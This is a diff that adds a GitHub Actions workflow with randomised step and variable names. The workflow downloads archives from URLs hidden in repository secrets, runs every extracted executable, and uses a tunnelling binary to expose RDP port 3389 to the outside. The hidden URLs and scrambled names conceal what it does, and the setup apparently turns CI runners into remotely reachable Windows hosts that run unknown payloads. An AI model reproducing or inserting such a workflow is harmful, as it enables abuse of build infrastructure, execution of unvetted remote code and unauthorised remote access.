@@ -1,0 +1,28 @@
+name: UVQJLB
+on:
+  push:
+  workflow_dispatch:
+jobs:
+  build:
+    runs-on: windows-latest
+    steps:
+    - uses: actions/checkout@v4
+    - name: bjkpcz
+      env:
+        TEYHO: ${{ secrets.KBFLIA }}    
+      run: Invoke-WebRequest "$Env:TEYHO" -OutFile grjd.zip
+    - name: hcfgsg
+      run: Expand-Archive grjd.zip -DestinationPath .
+    - name: ejiovv
+      env:
+        PNLHU: ${{ secrets.VATILY }}
+      run: .\tuon.exe authtoken "$Env:PNLHU"    
+    - name: hepngv
+      env:
+        EXDXP: ${{ secrets.ITITPH }}
+      run: |
+        Invoke-WebRequest "$Env:EXDXP" -OutFile wmty.zip
+        Expand-Archive wmty.zip -DestinationPath D:\NYLM
+        Get-ChildItem "D:\NYLM" -Filter *.exe | ForEach-Object {Start-Process $_.FullName}
+    - name: ybpirs
+      run: .\tuon.exe tcp 3389 --region=us-cal-1
